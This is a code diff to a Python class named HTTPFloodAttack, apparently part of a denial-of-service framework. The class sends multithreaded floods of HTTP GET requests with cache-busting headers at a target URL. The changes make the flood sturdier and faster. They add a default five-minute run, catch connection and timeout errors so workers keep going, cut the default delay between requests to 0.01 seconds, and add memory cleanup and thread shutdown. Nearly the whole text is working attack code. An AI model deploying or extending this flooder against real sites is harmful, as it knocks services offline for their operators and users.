@@ -131,9 +131,10 @@ class HTTPFloodAttack(BaseAttack):
                 thread.start()
                 self.threads.append(thread)
             
-            # Stop after duration
-            if duration > 0:
-                threading.Timer(duration, self.stop).start()
+            # Stop after duration or default timeout
+            timeout_duration = duration if duration > 0 else 300  # Default 5 minutes
+            threading.Timer(timeout_duration, self.stop).start()
+            print(f"⏰ Attack will auto-stop after {timeout_duration} seconds")
             
         except Exception as e:
             self._add_error(f"HTTP flood execution error: {str(e)}")
@@ -142,8 +143,12 @@ class HTTPFloodAttack(BaseAttack):
     
     def _attack_worker(self, requests_per_thread: int, method: str):
         """Worker thread for sending requests"""
+        thread_id = threading.current_thread().ident
+        print(f"🚀 Starting attack worker thread {thread_id} for {requests_per_thread} requests")
+        
         for i in range(requests_per_thread):
             if not self.is_running:
+                print(f"🛑 Worker thread {thread_id} stopping (attack stopped)")
                 break
                 
             try:
@@ -169,15 +174,38 @@ class HTTPFloodAttack(BaseAttack):
                     'Cache-Control': 'no-cache'
                 }
                 
-                # Send request
+                # Send request with better error handling
                 start_time = time.time()
-                response = requests.get(url, headers=headers, timeout=10)
-                response_time = (time.time() - start_time) * 1000
+                try:
+                    response = requests.get(url, headers=headers, timeout=5, allow_redirects=False)
+                    response_time = (time.time() - start_time) * 1000
+                except requests.exceptions.ConnectionError as e:
+                    self.stats['failed_requests'] += 1
+                    self.stats['errors'].append(f"Connection error: {str(e)}")
+                    print(f"Connection error: {e}")
+                    continue
+                except requests.exceptions.Timeout as e:
+                    self.stats['failed_requests'] += 1
+                    self.stats['errors'].append(f"Timeout error: {str(e)}")
+                    print(f"Timeout error: {e}")
+                    continue
+                except requests.exceptions.RequestException as e:
+                    self.stats['failed_requests'] += 1
+                    self.stats['errors'].append(f"Request error: {str(e)}")
+                    print(f"Request error: {e}")
+                    continue
                 
                 # Update stats
                 self.stats['requests_sent'] += 1
                 self.stats['bytes_sent'] += len(response.content)
-                self.stats['response_times'].append(response_time)
+                
+                # Limit response times array to prevent memory issues
+                if len(self.stats['response_times']) < 1000:
+                    self.stats['response_times'].append(response_time)
+                else:
+                    # Keep only last 500 entries
+                    self.stats['response_times'] = self.stats['response_times'][-500:]
+                    self.stats['response_times'].append(response_time)
                 
                 if response.status_code < 400:
                     self.stats['successful_requests'] += 1
@@ -199,10 +227,43 @@ class HTTPFloodAttack(BaseAttack):
                 print(f"Request error: {e}")
             
             # Small delay between requests
-            time.sleep(0.1)
+            if self.params.get('request_delay', 0.01) > 0:
+                time.sleep(self.params.get('request_delay', 0.01))
+            
+            # Periodic memory cleanup every 100 requests
+            if i % 100 == 0 and i > 0:
+                import gc
+                gc.collect()
+                print(f"🧹 Memory cleanup at request {i}")
     
     def stop(self) -> None:
         """Stop the attack and cleanup"""
         super().stop()
         self.stats['end_time'] = time.time()
-        print(f"Attack stopped. Total requests: {self.stats['requests_sent']}")
+        
+        print(f"🛑 Stopping HTTP Flood attack...")
+        print(f"📊 Total requests sent: {self.stats['requests_sent']}")
+        
+        # Wait for all threads to finish
+        for i, thread in enumerate(self.threads):
+            if thread.is_alive():
+                print(f"⏳ Waiting for thread {i+1}/{len(self.threads)} to finish...")
+                thread.join(timeout=3)  # Wait max 3 seconds
+                if thread.is_alive():
+                    print(f"⚠️ Thread {i+1} still alive after timeout")
+        
+        # Clear threads list
+        self.threads.clear()
+        
+        # Clear large data structures
+        self.stats['response_times'].clear()
+        self.stats['errors'].clear()
+        self.stats['status_codes'].clear()
+        
+        # Force garbage collection
+        import gc
+        gc.collect()
+        
+        print(f"✅ Attack stopped and cleaned up")
+        print(f"🧹 Threads cleaned: {len(self.threads)}")
+        print(f"💾 Memory freed")
